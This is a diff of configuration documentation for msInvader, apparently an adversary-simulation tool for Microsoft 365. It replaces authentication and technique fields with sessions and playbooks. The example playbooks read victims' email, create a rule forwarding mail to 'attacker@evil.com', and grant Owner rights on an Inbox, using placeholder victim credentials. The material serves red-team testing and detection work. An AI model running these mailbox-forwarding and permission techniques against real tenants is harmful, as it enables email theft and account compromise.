@@ -15,84 +15,90 @@ playbooks:
   # Playbooks containing techniques and their parameters
 ```
 
-
 ## Authentication Section
 
-This section details the authentication method msInvader will use to interact with M365 and Azure environments. It supports different OAuth flows tailored to various simulation needs.
+The `authentication` section contains tenant-level details required for msInvader to interact with M365 and Azure environments.
 
 ### Fields Description:
-
-Depending on the `auth_method` defined on the techniques section, certain fields may be required:
 
 - **tenant_id**: The unique identifier of the Azure or O365 tenant that the application is registering with. Required for all authentication flows.
 
-- **client_id**: The application (client) ID that's assigned to your app by Azure when the app is registered. It uniquely identifies the application within the Azure AD tenant. Required for the Client Credentials flow.
+---
 
-- **client_secret**: A secret string that the application uses to prove its identity when requesting a token. Also referred to as application password. Required for the Client Credentials flow.
+## Sessions Section
 
-- **username**: The username of the user you want to authenticate as. This is typically an email address. Required for Resource Owner Password Credentials flow.
-
-- **password**: The password of the user you want to authenticate as. Required for Resource Owner Password Credentials flow.
-
-
-
-### Examples:
-
-```yaml
-authentication:
-  tenant_id: "your-tenant-id"
-  client_id: "your-client-id"
-  client_secret: "your-client-secret"
-```
-
-```yaml
-authentication:
-  tenant_id: "your-tenant-id"
-  username: "victim@constoso.com"
-  password: "password"
-```
-
-## Techniques Section
-
-In this section, users can list the adversary techniques they want msInvader to simulate. Each technique is configured with specific parameters that define how the simulation will be executed.
+The `sessions` section defines reusable authentication contexts for different users or accounts. Each session specifies the **authentication type** and relevant credentials.
 
 ### Fields Description:
 
-- **technique**: Name of the technique to simulate.
-- **enabled**: Boolean (`True` or `False`) indicating if the technique should be simulated.
-- **parameters**: Nested key-value pairs that provide specific instructions for the technique simulation, such as the `method` to use, `mailbox` to target, etc.
-  - **auth_method**: Defines the OAuth flow for authentication. Options include:
-    - `resource_owner` for Resource Owner Password Credentials (ROPC) flow. 
-  **Note: This flow does not work for accounts with Multi-Factor Authentication (MFA) enabled.**
-    - `device_code` for Device Code flow.
-    - `client_credentials` for Client Credentials flow.
-  - **access_method**: Defines how msInvader interacts with Exchange Online, specifying the API used for communication. 
-    - `graph`: Utilizes the Microsoft Graph API, offering comprehensive capabilities across Microsoft 365 services.
-    - `ews`: Employs Exchange Web Services, facilitating traditional email operations within Exchange Online.
-    - `rest`: Leverages RESTful APIs, including those used by the Exchange Online PowerShell module, for various administrative tasks.
-
+- **type**: The authentication flow to use. Supported types:
+  - `resource_owner`: Resource Owner Password Credentials flow.  
+  - `device_code`: Device Code flow (supports MFA-enabled accounts).
+- **username**: The username or email address for authentication.
+- **password**: The password for Resource Owner Password Credentials flow.
 
 ### Example:
 
 ```yaml
+sessions:
+  victim1:
+    type: "resource_owner"
+    username: "victim1@contoso.com"
+    password: "SuperPass!!!"
 
-techniques:
-  technique: "read_email"
-    enabled: True
-    parameters:
-      auth_method: "client_credentials"
-      access_method: "graph"
-      mailbox: "user@example.com"
-      limit: 10
+  victim2:
+    type: "device_code"
+    username: "victim2@contoso.com"
+```
 
-  technique: "create_rule"
-    enabled: False
-    parameters:
-      auth_method: "resource_owner"
-      access_method: "ews"
-      mailbox: "user@example.com"
-      rule_name: "Forward All Emails"
-      forward_to: "attacker@example.com"
+## Playbooks Section
+
+The `playbooks` section groups techniques into logical workflows, making it easier to simulate adversary scenarios. Each playbook has a **name**, **description**, and a list of techniques.
+
+### Fields Description:
+
+- **name**: The name of the playbook.
+- **description**: A brief explanation of the playbook's purpose.
+- **techniques**: A list of techniques to simulate.
+  - **technique**: Name of the technique.
+  - **enabled**: Boolean (`True` or `False`) to activate the technique.
+  - **parameters**: Nested key-value pairs defining technique-specific settings.
+    - **session**: Specifies the session to use for authentication.
+    - **access_method**: Defines the API used (`graph`, `ews`, or `rest`).
+
+### Example:
+
+```yaml
+playbooks:
+  - name: "M365 Adversary Simulation"
+    description: "Simulate email manipulation techniques."
+    techniques:
+      - technique: "read_email"
+        enabled: True
+        parameters:
+          session: "victim1"
+          access_method: "graph"
+          mailbox: "victim1@contoso.com"
+          limit: 10
+
+      - technique: "create_rule"
+        enabled: True
+        parameters:
+          session: "victim1"
+          access_method: "graph"
+          mailbox: "victim1@contoso.com"
+          rule_name: "Forward Emails"
+          forward_to: "attacker@evil.com"
+
+      - technique: "add_folder_permission"
+        enabled: True
+        parameters:
+          session: "victim2"
+          access_method: "rest"
+          mailbox: "victim2@contoso.com"
+          folder: "Inbox"
+          grantee: "Default"
+          access_rights: "Owner"
 ```
 
 ## Configuring Your File
